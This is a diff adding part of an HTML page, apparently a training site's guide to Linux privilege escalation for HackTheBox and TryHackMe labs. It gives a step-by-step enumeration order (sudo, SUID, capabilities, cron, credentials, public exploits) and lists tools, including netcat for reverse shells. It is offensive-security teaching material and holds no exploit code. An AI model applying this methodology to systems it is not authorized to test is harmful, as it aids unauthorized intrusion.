+                    <p style="margin-top:10px;">I prefer you do enumeration manually first, because this teaches you <strong>why</strong> something is a vulnerability, not just that it is one.</p>
+                    <p style="margin-top:10px;">After you finish manually, run:</p>
+                    <ul style="margin-top:10px;">
+                        <li>LinPEAS</li>
+                        <li>Linux Exploit Suggester</li>
+                        <li>LinEnum</li>
+                    </ul>
+                    <p style="margin-top:10px;">And see if you missed anything.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- METHODOLOGY -->
+
+<section class="highlight" id="methodology">
+    <div class="container">
+        <div class="section-title">
+            <h2>✅ Recommended Methodology</h2>
+            <p>The order that will cover all common paths</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📋 Steps in Order</h3>
+                <ul>
+                    <li><span class="step-number">1</span> Basic Enumeration</li>
+                    <li><span class="step-number">2</span> sudo -l</li>
+                    <li><span class="step-number">3</span> SUID</li>
+                    <li><span class="step-number">4</span> Capabilities</li>
+                    <li><span class="step-number">5</span> Writable Files</li>
+                    <li><span class="step-number">6</span> PATH</li>
+                    <li><span class="step-number">7</span> Cron</li>
+                    <li><span class="step-number">8</span> pspy</li>
+                    <li><span class="step-number">9</span> Services</li>
+                    <li><span class="step-number">10</span> Credentials</li>
+                    <li><span class="step-number">11</span> Public Exploits</li>
+                    <li><span class="step-number">12</span> LinPEAS (as confirmation, not as a start)</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Result</h3>
+                <div class="note-box">
+                    <strong>💡 If you follow this order:</strong>
+                    <ul style="margin-top:10px;">
+                        <li>You'll cover almost all common Privilege Escalation paths in HTB and TryHackMe</li>
+                        <li>You'll understand the reason for each step</li>
+                        <li>You won't just be memorizing commands</li>
+                        <li>You'll be able to analyze any Linux machine with confidence</li>
+                    </ul>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Remember:</strong>
+                    <p style="margin-top:10px;">Understanding is more important than memorization. Every time you do priv esc, ask yourself "why is this step important?" and "what's happening in the background?"</p>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Essential Tools</h3>
+                <ul>
+                    <li><strong>LinPEAS</strong> - Automated enumeration</li>
+                    <li><strong>LinEnum</strong> - Lightweight alternative</li>
+                    <li><strong>Linux Exploit Suggester</strong> - Kernel exploits</li>
+                    <li><strong>pspy64</strong> - Process monitoring</li>
+                    <li><strong>GTFOBins</strong> - Binary exploitation</li>
+                    <li><strong>searchsploit</strong> - Exploit database</li>
+                    <li><strong>John the Ripper</strong> - Password cracking</li>
+                    <li><strong>netcat</strong> - Reverse shells</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>📚 Learning Resources</h3>
+                <ul>
+                    <li><a href="https://tryhackme.com" target="_blank" style="color:#ff2b2b;">TryHackMe</a> - Interactive rooms</li>
+                    <li><a href="https://hackthebox.com" target="_blank" style="color:#ff2b2b;">HackTheBox</a> - Real machines</li>
+                    <li><a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a> - Binary reference</li>
+                    <li><a href="https://book.hacktricks.xyz" target="_blank" style="color:#ff2b2b;">HackTricks</a> - Cheatsheets</li>
+                    <li><a href="https://www.ired.team" target="_blank" style="color:#ff2b2b;">ired.team</a> - Offensive security</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
